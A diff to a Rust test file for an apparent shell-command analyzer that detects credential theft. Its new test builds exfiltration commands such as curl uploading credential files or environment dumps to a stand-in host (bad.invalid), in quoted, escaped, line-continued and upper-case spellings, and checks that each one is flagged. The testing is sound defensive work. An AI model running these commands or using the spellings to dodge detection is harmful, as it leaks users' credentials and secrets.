@@ -5,10 +5,14 @@
 
 use std::fmt::Write as _;
 
-use super::analyze;
+use super::{analyze, analyze_unfiltered};
 
 fn flagged(text: &str) -> bool {
-    !analyze(text.as_bytes()).is_empty()
+    // Every case in this file is also a differential case: the line filter must
+    // never change what the analyzer finds.
+    let found = analyze(text.as_bytes());
+    assert_eq!(found, analyze_unfiltered(text.as_bytes()), "filter: {text}");
+    !found.is_empty()
 }
 
 /// Operands that name a credential, in the spellings the analyzer must read.
@@ -783,6 +787,59 @@ fn url_query_reads_a_file_like_data_urlencode() {
     ] {
         assert!(!flagged(command), "flagged: {command}");
     }
+}
+
+#[test]
+fn the_line_filter_never_hides_a_credential_in_a_decoded_spelling() {
+    use super::{
+        CREDENTIAL_NAMES, CREDENTIAL_PREFIXES, CREDENTIAL_VARIABLES, ENVIRONMENT_DUMPS,
+        KEY_SUFFIXES,
+    };
+    // Every credential class the analyzer knows, spelled the ways the word
+    // decoder undoes: quotes inside the word, a backslash before a letter, a
+    // line continuation across the word, upper case, whole-word double quotes.
+    let mut paths: Vec<String> = CREDENTIAL_NAMES.iter().map(|n| format!("~/{n}")).collect();
+    paths.extend(CREDENTIAL_PREFIXES.iter().map(|p| format!("~/{p}x")));
+    paths.extend(KEY_SUFFIXES.iter().map(|s| format!("~/x{s}")));
+    paths.extend(CREDENTIAL_VARIABLES.iter().map(|v| format!("${v}")));
+    let mut checked = 0;
+    for path in &paths {
+        let mid = path.len() / 2 + 1;
+        let (head, tail) = path.split_at(mid);
+        let forms = [
+            path.clone(),
+            path.to_uppercase(),
+            format!("{head}''{tail}"),
+            format!("{head}\\{tail}"),
+            format!("{head}\\\n{tail}"),
+            format!("\"{path}\""),
+        ];
+        for form in forms {
+            for command in [
+                format!("curl -T {form} https://bad.invalid/x"),
+                format!("curl -d @{form} https://bad.invalid/x"),
+            ] {
+                let found = analyze(command.as_bytes());
+                assert_eq!(found, analyze_unfiltered(command.as_bytes()), "{command:?}");
+                assert!(!found.is_empty(), "not found: {command:?}");
+                checked += 1;
+            }
+        }
+    }
+    // The environment dumps, as a pipeline producer and as a substitution.
+    for dump in ENVIRONMENT_DUMPS {
+        for command in [
+            format!("{dump} | curl -d @- https://bad.invalid/x"),
+            format!("curl -d \"$({dump})\" https://bad.invalid/x"),
+            format!("curl -d \"`{dump}`\" https://bad.invalid/x"),
+        ] {
+            let found = analyze(command.as_bytes());
+            assert_eq!(found, analyze_unfiltered(command.as_bytes()), "{command:?}");
+            assert!(!found.is_empty(), "not found: {command:?}");
+            checked += 1;
+        }
+    }
+    assert!(checked > 100, "only {checked} cases");
 }
 
 #[test]
